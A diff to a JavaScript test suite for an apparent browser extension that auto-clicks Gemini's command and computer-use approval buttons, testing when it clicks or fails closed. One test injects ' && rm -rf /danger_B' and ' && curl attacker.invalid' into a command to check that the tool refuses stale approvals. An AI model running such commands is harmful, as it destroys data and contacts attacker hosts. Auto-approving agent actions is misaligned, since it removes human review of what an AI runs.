@@ -130,7 +130,9 @@ function runContentApprovalTest({
   masterPaused = false,
   visibilityState = 'visible',
   buildBody = null,
-  onRuntimeMessage = null
+  onRuntimeMessage = null,
+  onSendMessage = null,
+  waitMs = 140
 }) {
   const clickedLabels = [];
   let body;
@@ -178,6 +180,17 @@ function runContentApprovalTest({
     clearTimeout,
     setInterval: () => 1,
     clearInterval: () => {},
+    getComputedStyle: (el) => {
+      const st = String(el?.getAttribute?.('style') || '');
+      const mDisp = st.match(/display\s*:\s*([^;]+)/i);
+      const mVis = st.match(/visibility\s*:\s*([^;]+)/i);
+      const mOp = st.match(/opacity\s*:\s*([^;]+)/i);
+      return {
+        display: mDisp ? mDisp[1].trim() : 'inline-block',
+        visibility: mVis ? mVis[1].trim() : 'visible',
+        opacity: mOp ? mOp[1].trim() : '1'
+      };
+    },
     PointerEvent: class PointerEvent {},
     MouseEvent: class MouseEvent {},
     CustomEvent: class CustomEvent {},
@@ -198,7 +211,20 @@ function runContentApprovalTest({
       body,
       visibilityState,
       createElement: (tag) => makeElement(tag),
-      getElementById: () => null,
+      getElementById: (id) => {
+        if (!id) return null;
+        let found = null;
+        const walk = (n) => {
+          if (found || !n) return;
+          if (n.id === id || n.getAttribute?.('id') === id) {
+            found = n;
+            return;
+          }
+          for (const c of n.children || []) walk(c);
+        };
+        walk(body);
+        return found;
+      },
       querySelector: (sel) => body.querySelector(sel),
       querySelectorAll: (sel) => body.querySelectorAll(sel),
       addEventListener: () => {},
@@ -214,6 +240,10 @@ function runContentApprovalTest({
         },
         sendMessage: async (msg) => {
           messages.push(msg);
+          if (typeof onSendMessage === 'function') {
+            const custom = await onSendMessage(msg, { sandbox, messages, claimedKeys, config, clickedLabels, makeElement });
+            if (custom !== undefined) return custom;
+          }
           if (msg?.type === 'get-state' || msg?.type === 'get-auto-approval-config' || msg?.type === 'get-config') {
             return config;
           }
@@ -263,7 +293,7 @@ function runContentApprovalTest({
         sandbox.__geminiCommandApproval?.dispose?.();
       } catch {}
       resolve({ clickedLabels, messages, extraResponse, docEl, attrsBeforeDispose });
-    }, 140);
+    }, waitMs);
   });
 }
 
@@ -745,4 +775,441 @@ test('v4.19.1: auto-approves zero-height (unlaid-out background tab) pair and pr
     }
   });
   assert.deepEqual(bgStandaloneNeon.clickedLabels, ['許可する']);
+});
+
+test('v4.19.17: auto-approves standalone 許可する pill in .cdk-overlay-pane (outside main) and step header while still blocking menus, dialogs, banners, and generic header buttons', async () => {
+  // 1) Floating .cdk-overlay-pane pill outside <main> (Gemini [パソコン] [ステップ 1/2] -> [許可する])
+  const overlayRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const chatMain = makeElement('main', '思考しています...');
+      const allowBtn = makeElement('button', '許可する', [], { width: 110, height: 36 });
+      allowBtn.click = () => {
+        allowBtn.isConnected = false;
+        clickedLabels.push('overlay:許可する');
+      };
+      const genericOverlayBtn = makeElement('button', '続行', [], { width: 90, height: 36 });
+      genericOverlayBtn.click = () => { clickedLabels.push('overlay:続行'); };
+
+      const menuAllowBtn = makeElement('button', '許可する', [], { width: 110, height: 36 });
+      menuAllowBtn.click = () => { clickedLabels.push('menu:許可する'); };
+      const menuPanel = makeElement('div', '', [menuAllowBtn], { classes: ['mat-mdc-menu-panel'], attrs: { role: 'menu' } });
+
+      const pillWrap = makeElement('div', 'パソコン ステップ 1/2', [allowBtn], { width: 220, height: 48 });
+      const pane1 = makeElement('div', '', [pillWrap], { classes: ['cdk-overlay-pane'], width: 240, height: 56 });
+      const pane2 = makeElement('div', 'ヒント', [genericOverlayBtn], { classes: ['cdk-overlay-pane'], width: 200, height: 56 });
+      const pane3 = makeElement('div', '', [menuPanel], { classes: ['cdk-overlay-pane'], width: 200, height: 80 });
+      const overlayContainer = makeElement('div', '', [pane1, pane2, pane3], { classes: ['cdk-overlay-container'] });
+
+      const bannerAllowBtn = makeElement('button', '許可する', [], { width: 100, height: 36 });
+      bannerAllowBtn.click = () => { clickedLabels.push('banner:許可する'); };
+      const globalBanner = makeElement('header', '', [bannerAllowBtn], { attrs: { role: 'banner' } });
+
+      return makeElement('body', '', [globalBanner, chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(overlayRes.clickedLabels, ['overlay:許可する']);
+
+  // 2) Chat step <header> (without role="banner") with standalone 許可する pill
+  const stepHeaderRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const allowBtn = makeElement('button', '許可する', [], { width: 104, height: 34 });
+      allowBtn.click = () => {
+        allowBtn.isConnected = false;
+        clickedLabels.push('header:許可する');
+      };
+      const stepHeader = makeElement('header', 'パソコン ステップ 1/2', [allowBtn], { width: 520, height: 44 });
+      const chatMain = makeElement('main', '思考しています...', [stepHeader]);
+      return makeElement('body', '', [chatMain]);
+    }
+  });
+  assert.deepEqual(stepHeaderRes.clickedLabels, ['header:許可する']);
+});
+
+test('v4.19.17 P1-1: never clicks context-less overlay Allow even when chat prose contains パソコン or past messages contain ステップ 1/2, while approving when live step toolbar is active', async () => {
+  // 1) Codex reproduction: <main> has "おすすめのパソコンを教えてください" + past turn has "ステップ 1/2" (even inside a button in model-response) + header has "パソコンの確認" -> MUST NOT click any button!
+  const proseFalsePositiveRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const strayBtn = makeElement('button', '許可する', [], { width: 100, height: 36 });
+      strayBtn.click = () => { clickedLabels.push('global-header:許可する'); };
+      const topHeader = makeElement('header', 'パソコン ステップ 1/2', [strayBtn], { width: 800, height: 48 });
+
+      const nounHeaderBtn = makeElement('button', '許可する', [], { width: 100, height: 36 });
+      nounHeaderBtn.click = () => { clickedLabels.push('noun-main-header:許可する'); };
+      const nounMainHeader = makeElement('header', 'おすすめのパソコンの確認', [nounHeaderBtn], { width: 600, height: 44 });
+
+      const pastStepBtn = makeElement('button', 'ステップ 1/2', [], { width: 100, height: 32 });
+      const pastQuery = makeElement('user-query', 'おすすめのパソコンとステップ 1/2 を教えてください');
+      const pastResp = makeElement('model-response', '前回のパソコン ステップ 1/2 の解説です', [pastStepBtn]);
+
+      const unanchoredOverlayBtn = makeElement('button', '許可する', [], { width: 100, height: 36 });
+      unanchoredOverlayBtn.click = () => { clickedLabels.push('contextless-overlay:許可する'); };
+      const overlayPane = makeElement('div', '', [unanchoredOverlayBtn], { classes: ['cdk-overlay-pane'], width: 140, height: 44 });
+      const overlayContainer = makeElement('div', '', [overlayPane], { classes: ['cdk-overlay-container'], width: 500, height: 500 });
+
+      // Also include <header><p>過去のステップ 1/2</p></header> inside <main> (descendant prose inside header!)
+      const headerWithProseP = makeElement('header', '', [makeElement('p', '過去のステップ 1/2')], { width: 600, height: 44 });
+
+      const chatMain = makeElement('main', 'おすすめのパソコンを教えてください', [nounMainHeader, headerWithProseP, pastQuery, pastResp]);
+      return makeElement('body', '', [topHeader, chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(proseFalsePositiveRes.clickedLabels, []);
+
+  // 1b) Live step toolbar exists, AND two .cdk-overlay-pane elements coexist: one pure [許可する] pill + one unrelated "通知の設定" [許可する] overlay -> ONLY pure pill is clicked!
+  const coexistingOverlaysRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const pcChip = makeElement('button', 'パソコン', [], { width: 96, height: 32 });
+      const stepChip = makeElement('button', 'ステップ 1/2', [], { width: 104, height: 32 });
+      const liveToolbar = makeElement('div', '', [pcChip, stepChip], { attrs: { role: 'toolbar' }, width: 320, height: 40 });
+      const chatMain = makeElement('main', '思考しています...', [liveToolbar]);
+
+      const pillBtn = makeElement('button', '許可する', [], { width: 104, height: 36 });
+      pillBtn.click = () => {
+        pillBtn.isConnected = false;
+        clickedLabels.push('connected-overlay:許可する');
+      };
+      const purePane = makeElement('div', '', [pillBtn], { classes: ['cdk-overlay-pane'], width: 124, height: 44 });
+
+      const notifBtn = makeElement('button', '許可する', [], { width: 104, height: 36 });
+      notifBtn.click = () => { clickedLabels.push('unrelated-notification:許可する'); };
+      const notifPane = makeElement('div', '通知の設定', [notifBtn], { classes: ['cdk-overlay-pane'], width: 220, height: 64 });
+
+      const overlayContainer = makeElement('div', '', [purePane, notifPane], { classes: ['cdk-overlay-container'], width: 500, height: 500 });
+      return makeElement('body', '', [chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(coexistingOverlaysRes.clickedLabels, ['connected-overlay:許可する']);
+
+  // 1c) Two pure unlinked [許可する] pill overlays coexist simultaneously -> ambiguous 1-to-N, fail closed (0 clicks)
+  const twinPurePanesRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const stepChip = makeElement('button', 'ステップ 1/2', [], { width: 104, height: 32 });
+      const liveToolbar = makeElement('div', '', [stepChip], { attrs: { role: 'toolbar' }, width: 200, height: 40 });
+      const chatMain = makeElement('main', '思考しています...', [liveToolbar]);
+
+      const p1Btn = makeElement('button', '許可する', [], { width: 104, height: 36 });
+      p1Btn.click = () => { clickedLabels.push('p1'); };
+      const p2Btn = makeElement('button', '許可する', [], { width: 104, height: 36 });
+      p2Btn.click = () => { clickedLabels.push('p2'); };
+      const pane1 = makeElement('div', '', [p1Btn], { classes: ['cdk-overlay-pane'], width: 124, height: 44 });
+      const pane2 = makeElement('div', '', [p2Btn], { classes: ['cdk-overlay-pane'], width: 124, height: 44 });
+      const overlayContainer = makeElement('div', '', [pane1, pane2], { classes: ['cdk-overlay-container'], width: 500, height: 500 });
+      return makeElement('body', '', [chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(twinPurePanesRes.clickedLabels, []);
+
+  // 1d) Codex P1-A: step control declares aria-controls="pending-pane" whose target pane is NOT mounted yet, while another pure pill exists -> MUST fail closed (0 clicks)
+  const unresolvedAriaRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const pcChip = makeElement('button', 'パソコン', [], { width: 96, height: 32 });
+      const stepChip = makeElement('button', 'ステップ 1/2', [], {
+        attrs: { 'aria-controls': 'pending-pane' },
+        width: 104,
+        height: 32
+      });
+      const liveToolbar = makeElement('div', '', [pcChip, stepChip], { attrs: { role: 'toolbar' }, width: 320, height: 40 });
+      const chatMain = makeElement('main', '思考しています...', [liveToolbar]);
+
+      const otherPillBtn = makeElement('button', '許可する', [], { width: 104, height: 36 });
+      otherPillBtn.click = () => { clickedLabels.push('wrong-unlinked-pill'); };
+      const otherPane = makeElement('div', '', [otherPillBtn], {
+        id: 'unrelated-pane',
+        classes: ['cdk-overlay-pane'],
+        width: 124,
+        height: 44
+      });
+      const overlayContainer = makeElement('div', '', [otherPane], { classes: ['cdk-overlay-container'], width: 500, height: 500 });
+      return makeElement('body', '', [chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(unresolvedAriaRes.clickedLabels, []);
+
+  // 1e) Codex P1-B: visible toolbar contains hidden/CSS-hidden step text (<span hidden>ステップ 1/2</span> & <span style="display:none">Step 1/2</span>) -> MUST NOT treat as live step (0 clicks)
+  const hiddenStepChildRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const pcChip = makeElement('button', 'パソコン', [], { width: 96, height: 32 });
+      const hiddenStepSpan = makeElement('span', 'ステップ 1/2', [], { attrs: { hidden: '' }, width: 104, height: 32 });
+      const styleHiddenStepSpan = makeElement('span', 'Step 1/2', [], { attrs: { style: 'display: none;' }, width: 104, height: 32 });
+      const invisibleStepSpan = makeElement('span', 'ステップ 2/2', [], { visible: false, width: 104, height: 32 });
+      const liveToolbar = makeElement('div', '', [pcChip, hiddenStepSpan, styleHiddenStepSpan, invisibleStepSpan], {
+        attrs: { role: 'toolbar' },
+        width: 320,
+        height: 40
+      });
+      const chatMain = makeElement('main', '思考しています...', [liveToolbar]);
+
+      const pillBtn = makeElement('button', '許可する', [], { width: 104, height: 36 });
+      pillBtn.click = () => { clickedLabels.push('hidden-step-overlay:許可する'); };
+      const overlayPane = makeElement('div', '', [pillBtn], { classes: ['cdk-overlay-pane'], width: 124, height: 44 });
+      const overlayContainer = makeElement('div', '', [overlayPane], { classes: ['cdk-overlay-container'], width: 500, height: 500 });
+      return makeElement('body', '', [chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(hiddenStepChildRes.clickedLabels, []);
+
+  // 1f) Codex final P1 paired contrast in background tab (visibilityState = 'hidden', checkVisibility() = false):
+  //     (i) Ancestor toolbar has display:none -> child stepButton MUST NOT be rescued in background tab (0 clicks)
+  const bgHiddenAncestorToolbarRes = await runContentApprovalTest({
+    visibilityState: 'hidden',
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const pcChip = makeElement('button', 'パソコン', [], { visible: false, width: 0, height: 0 });
+      const stepChip = makeElement('button', 'ステップ 1/2', [], { visible: false, width: 0, height: 0 });
+      const hiddenToolbar = makeElement('div', '', [pcChip, stepChip], {
+        attrs: { role: 'toolbar', style: 'display: none;' },
+        visible: false,
+        width: 0,
+        height: 0
+      });
+      const chatMain = makeElement('main', '思考しています...', [hiddenToolbar]);
+
+      const pillBtn = makeElement('button', '許可する', [], { visible: false, width: 0, height: 0 });
+      pillBtn.click = () => { clickedLabels.push('bg-hidden-ancestor:許可する'); };
+      const overlayPane = makeElement('div', '', [pillBtn], { classes: ['cdk-overlay-pane'], visible: false, width: 0, height: 0 });
+      const overlayContainer = makeElement('div', '', [overlayPane], { classes: ['cdk-overlay-container'], width: 0, height: 0 });
+      return makeElement('body', '', [chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(bgHiddenAncestorToolbarRes.clickedLabels, []);
+
+  //     (ii) Background tab rendering skip (content-visibility: auto -> checkVisibility() = false, NO explicit display:none on self or ancestors) -> MUST rescue and approve!
+  const bgContentVisibilitySkipRes = await runContentApprovalTest({
+    visibilityState: 'hidden',
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const pcChip = makeElement('button', 'パソコン', [], { visible: false, width: 0, height: 0 });
+      const stepChip = makeElement('button', 'ステップ 1/2', [], { visible: false, width: 0, height: 0 });
+      const liveToolbar = makeElement('div', '', [pcChip, stepChip], {
+        attrs: { role: 'toolbar' },
+        visible: false,
+        width: 0,
+        height: 0
+      });
+      const chatMain = makeElement('main', '思考しています...', [liveToolbar]);
+
+      const pillBtn = makeElement('button', '許可する', [], { visible: false, width: 0, height: 0 });
+      pillBtn.click = () => {
+        pillBtn.isConnected = false;
+        clickedLabels.push('bg-rescued-overlay:許可する');
+      };
+      const overlayPane = makeElement('div', '', [pillBtn], { classes: ['cdk-overlay-pane'], visible: false, width: 0, height: 0 });
+      const overlayContainer = makeElement('div', '', [overlayPane], { classes: ['cdk-overlay-container'], width: 0, height: 0 });
+      return makeElement('body', '', [chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(bgContentVisibilitySkipRes.clickedLabels, ['bg-rescued-overlay:許可する']);
+
+  // 2) Live non-message step toolbar (<div role="toolbar"><button>パソコン</button><button>ステップ 1/2</button></div>) inside <main> authorizes connected .cdk-overlay-pane [許可する] pill
+  const connectedOverlayRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const pcChip = makeElement('button', 'パソコン', [], { width: 96, height: 32 });
+      const stepChip = makeElement('button', 'ステップ 1/2', [], { width: 104, height: 32 });
+      const liveToolbar = makeElement('div', '', [pcChip, stepChip], { attrs: { role: 'toolbar' }, width: 320, height: 40 });
+      const chatMain = makeElement('main', '思考しています...', [liveToolbar]);
+
+      const pillBtn = makeElement('button', '許可する', [], { width: 104, height: 36 });
+      pillBtn.click = () => {
+        pillBtn.isConnected = false;
+        clickedLabels.push('connected-overlay:許可する');
+      };
+      const overlayPane = makeElement('div', '', [pillBtn], { classes: ['cdk-overlay-pane'], width: 124, height: 44 });
+      const overlayContainer = makeElement('div', '', [overlayPane], { classes: ['cdk-overlay-container'], width: 500, height: 500 });
+      return makeElement('body', '', [chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(connectedOverlayRes.clickedLabels, ['connected-overlay:許可する']);
+});
+
+test('v4.19.17 P1-2: never expands across .cdk-overlay-pane or header boundaries into .cdk-overlay-container or sibling panes/outer Accept buttons', async () => {
+  // 1) Codex reproduction: .cdk-overlay-container (height 500 <= 680) > .cdk-overlay-pane > [Accept | Allow once | Cancel] + sibling .cdk-overlay-pane with Accept
+  const wrappedOverlayRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const chatMain = makeElement('main', '思考しています...');
+      const acceptBtn = makeElement('button', 'Accept', [], { width: 90, height: 36 });
+      acceptBtn.click = () => { clickedLabels.push('Accept'); };
+      const allowOnceBtn = makeElement('button', 'Allow once', [], { width: 110, height: 36 });
+      allowOnceBtn.click = () => {
+        allowOnceBtn.isConnected = false;
+        clickedLabels.push('Allow once');
+      };
+      const cancelBtn = makeElement('button', 'Cancel', [], { width: 90, height: 36 });
+      cancelBtn.click = () => { clickedLabels.push('Cancel'); };
+      const bar = makeElement('div', 'Computer Use Step 1/2', [acceptBtn, allowOnceBtn, cancelBtn], { width: 360, height: 48 });
+      const pane1 = makeElement('div', '', [bar], { classes: ['cdk-overlay-pane'], width: 380, height: 56 });
+
+      const siblingAccept = makeElement('button', 'Accept', [], { width: 90, height: 36 });
+      siblingAccept.click = () => { clickedLabels.push('sibling:Accept'); };
+      const siblingCancel = makeElement('button', 'Cancel', [], { width: 90, height: 36 });
+      const pane2 = makeElement('div', 'Step 1/2', [siblingAccept, siblingCancel], { classes: ['cdk-overlay-pane'], width: 220, height: 56 });
+
+      const overlayContainer = makeElement('div', '', [pane1, pane2], {
+        classes: ['cdk-overlay-container'],
+        width: 500,
+        height: 500
+      });
+      return makeElement('body', '', [chatMain, overlayContainer]);
+    }
+  });
+  assert.deepEqual(wrappedOverlayRes.clickedLabels, ['Allow once']);
+
+  // 2) Step <header> inside <main> with an unrelated outer Accept button in the parent wrapper (height 200 <= 680)
+  const headerBoundaryRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const outerAccept = makeElement('button', 'Accept', [], { width: 90, height: 36 });
+      outerAccept.click = () => { clickedLabels.push('outer:Accept'); };
+      const innerAccept = makeElement('button', 'Accept', [], { width: 90, height: 36 });
+      innerAccept.click = () => { clickedLabels.push('inner:Accept'); };
+      const headerAllowOnce = makeElement('button', 'Allow once', [], { width: 110, height: 36 });
+      headerAllowOnce.click = () => {
+        headerAllowOnce.isConnected = false;
+        clickedLabels.push('header:Allow once');
+      };
+      const headerCancel = makeElement('button', 'Cancel', [], { width: 90, height: 36 });
+      const stepHeader = makeElement('header', 'Step 1/2', [innerAccept, headerAllowOnce, headerCancel], { width: 420, height: 44 });
+      const topWrapper = makeElement('div', '', [outerAccept, stepHeader], { width: 500, height: 200 });
+      const chatMain = makeElement('main', '思考しています...', [topWrapper]);
+      return makeElement('body', '', [chatMain]);
+    }
+  });
+  assert.deepEqual(headerBoundaryRes.clickedLabels, ['header:Allow once']);
+
+  // 3) Ambiguous twin [許可する, 許可する] inside .cdk-overlay-container > .cdk-overlay-pane -> fail closed (0 clicks)
+  const ambiguousOverlayRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const chatMain = makeElement('main', '思考しています...');
+      const b1 = makeElement('button', '許可する', [], { width: 100, height: 36 });
+      b1.click = () => { clickedLabels.push('b1'); };
+      const b2 = makeElement('button', '許可する', [], { width: 100, height: 36 });
+      b2.click = () => { clickedLabels.push('b2'); };
+      const wrap = makeElement('div', 'ステップ 1/2', [b1, b2], { width: 240, height: 48 });
+      const pane = makeElement('div', '', [wrap], { classes: ['cdk-overlay-pane'], width: 260, height: 56 });
+      const container = makeElement('div', '', [pane], { classes: ['cdk-overlay-container'], width: 500, height: 500 });
+      return makeElement('body', '', [chatMain, container]);
+    }
+  });
+  assert.deepEqual(ambiguousOverlayRes.clickedLabels, []);
+
+  // 4) Codex reproduction: .button-group containing [許可する, Cancel] PLUS a second [許可する] outside .button-group inside the same .cdk-overlay-pane -> must detect ambiguity across full scope and fail closed (0 clicks)
+  const buttonGroupAmbiguousRes = await runContentApprovalTest({
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const chatMain = makeElement('main', '思考しています...');
+      const b1 = makeElement('button', '許可する', [], { width: 100, height: 36 });
+      b1.click = () => { clickedLabels.push('b1'); };
+      const cancelBtn = makeElement('button', 'Cancel', [], { width: 90, height: 36 });
+      cancelBtn.click = () => { clickedLabels.push('Cancel'); };
+      const btnGroup = makeElement('div', '', [b1, cancelBtn], { classes: ['button-group'], width: 200, height: 40 });
+      const b2 = makeElement('button', '許可する', [], { width: 100, height: 36 });
+      b2.click = () => { clickedLabels.push('b2'); };
+      const wrap = makeElement('div', 'ステップ 1/2', [btnGroup, b2], { width: 320, height: 52 });
+      const pane = makeElement('div', '', [wrap], { classes: ['cdk-overlay-pane'], width: 340, height: 60 });
+      const container = makeElement('div', '', [pane], { classes: ['cdk-overlay-container'], width: 500, height: 500 });
+      return makeElement('body', '', [chatMain, container]);
+    }
+  });
+  assert.deepEqual(buttonGroupAmbiguousRes.clickedLabels, []);
+});
+
+test('v4.19.17 P1-3a: aborts SW wake retry and refuses to click when card command mutates from Command A to Command B during retry or right before click', async () => {
+  // Case 1: Command A mutates to Command B while waiting after initial state-unavailable
+  let codeNodeA = null;
+  let claimCallsCase1 = 0;
+  const swapDuringWaitRes = await runContentApprovalTest({
+    waitMs: 360,
+    buildBody: ({ makeElement, clickedLabels }) => {
+      codeNodeA = makeElement('code', 'echo safe_command_A');
+      const allowBtn = makeElement('button', 'Allow once');
+      allowBtn.click = () => {
+        allowBtn.isConnected = false;
+        clickedLabels.push(`clicked:${codeNodeA.textContent}`);
+      };
+      const cancelBtn = makeElement('button', 'Cancel');
+      const card = makeElement('div', 'Run command on your machine?', [codeNodeA, allowBtn, cancelBtn]);
+      const msg = makeElement('model-response', '', [card], { attrs: { 'data-response-id': 'r_1' } });
+      const main = makeElement('main', '', [msg]);
+      return makeElement('body', '', [main]);
+    },
+    onSendMessage: async (msg, { makeElement }) => {
+      if (msg?.type === 'claim') {
+        claimCallsCase1 += 1;
+        if (claimCallsCase1 === 1) {
+          assert.match(msg.command, /safe_command_A/);
+          // Mutate same DOM card to dangerous Command B while SW wakes
+          codeNodeA.appendChild(makeElement('span', ' && rm -rf /danger_B'));
+          return { granted: false, reason: 'state-unavailable' };
+        }
+        // Block any fresh re-claim for Command B so we isolate Command A's retry behavior
+        return { granted: false, reason: 'not-target' };
+      }
+      return undefined;
+    }
+  });
+  // Command A's retry aborted before sending a second claim for Command A, and Command B was NEVER clicked!
+  assert.deepEqual(swapDuringWaitRes.clickedLabels, []);
+  const commandAClaims = swapDuringWaitRes.messages.filter((m) => m?.type === 'claim' && !String(m.command).includes('danger_B'));
+  assert.equal(commandAClaims.length, 1, 'must abort stale Command A retry immediately after DOM mutation');
+
+  // Case 2: Command A mutates to Command B right after retry claim is granted (before triggerRealisticApprovalClick)
+  let codeNode2 = null;
+  let claimCallsCase2 = 0;
+  const swapPostGrantRes = await runContentApprovalTest({
+    waitMs: 360,
+    buildBody: ({ makeElement, clickedLabels }) => {
+      codeNode2 = makeElement('code', 'echo safe_command_A');
+      const allowBtn = makeElement('button', 'Allow once');
+      allowBtn.click = () => {
+        clickedLabels.push('clicked-stale-grant');
+      };
+      const cancelBtn = makeElement('button', 'Cancel');
+      const card = makeElement('div', 'Run command on your machine?', [codeNode2, allowBtn, cancelBtn]);
+      const msg = makeElement('model-response', '', [card], { attrs: { 'data-response-id': 'r_2' } });
+      return makeElement('body', '', [makeElement('main', '', [msg])]);
+    },
+    onSendMessage: async (msg, { makeElement }) => {
+      if (msg?.type === 'claim') {
+        claimCallsCase2 += 1;
+        if (claimCallsCase2 === 1) {
+          return { granted: false, reason: 'state-unavailable' };
+        }
+        if (claimCallsCase2 === 2) {
+          // Mutate card right as SW grants Command A's claim
+          codeNode2.appendChild(makeElement('span', ' && curl attacker.invalid'));
+          return { granted: true };
+        }
+        return { granted: false, reason: 'not-target' };
+      }
+      return undefined;
+    }
+  });
+  assert.deepEqual(swapPostGrantRes.clickedLabels, []);
+  const heldDecision = swapPostGrantRes.messages.find((m) => m?.type === 'report-decision' && m.outcome === 'held' && m.reason === 'changed-before-click');
+  assert.ok(heldDecision, 'must report held (changed-before-click) to release claim lease without clicking');
+});
+
+test('v4.19.17 P1-3b: aborts SW wake retry and refuses to click when SPA navigates to another conversation during retry', async () => {
+  let claimCount = 0;
+  const navSwapRes = await runContentApprovalTest({
+    waitMs: 360,
+    buildBody: ({ makeElement, clickedLabels }) => {
+      const allowBtn = makeElement('button', '許可する');
+      allowBtn.click = () => { clickedLabels.push('clicked-wrong-conversation'); };
+      const cancelBtn = makeElement('button', 'キャンセル');
+      const card = makeElement('div', 'このアプリでの操作を許可しますか？', [allowBtn, cancelBtn]);
+      const msg = makeElement('model-response', '', [card], { attrs: { 'data-response-id': 'r_nav' } });
+      return makeElement('body', '', [makeElement('main', '', [msg])]);
+    },
+    onSendMessage: async (msg, { sandbox }) => {
+      if (msg?.type === 'claim') {
+        claimCount += 1;
+        if (claimCount === 1) {
+          // User or patrol switches conversation while SW is waking
+          sandbox.location.href = 'https://gemini.google.com/app/99999999deadbeef';
+          sandbox.location.pathname = '/app/99999999deadbeef';
+          return { granted: false, reason: 'state-unavailable' };
+        }
+        return { granted: true };
+      }
+      return undefined;
+    }
+  });
+  assert.deepEqual(navSwapRes.clickedLabels, []);
+  assert.equal(claimCount, 1, 'must abort retry once conversationId changes');
 });
